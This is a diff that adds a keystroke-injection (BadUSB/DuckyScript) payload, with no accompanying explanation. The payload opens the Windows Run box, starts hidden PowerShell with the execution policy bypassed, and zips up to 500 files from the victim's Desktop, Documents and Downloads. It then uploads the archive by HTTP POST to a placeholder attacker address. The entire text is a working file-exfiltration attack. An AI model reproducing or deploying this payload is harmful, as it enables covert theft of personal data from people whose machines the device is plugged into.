@@ -1,0 +1,11 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c
+STRING  "$z=$env:TEMP+'\dd.zip';$src=@("$env:USERPROFILE\Desktop","$env:USERPROFILE\Documents","$env:U
+STRING SERPROFILE\Downloads")|Where
+STRING  {Test-Path $_};Get-ChildItem $src -Recurse -Depth 3 -Force -EA 0|Where {$_.Length -lt 20MB
+STRING  -and $_.Name -notlike '~$*'}|Select -First 500|Compress-Archive -Dest $z -Force;if(Test-Path
+STRING  $z){$w=New-Object Net.WebClient;$w.UploadFile('http://#IP#:#PORT#/up','POST',$z)|Out-Null}"
+ENTER
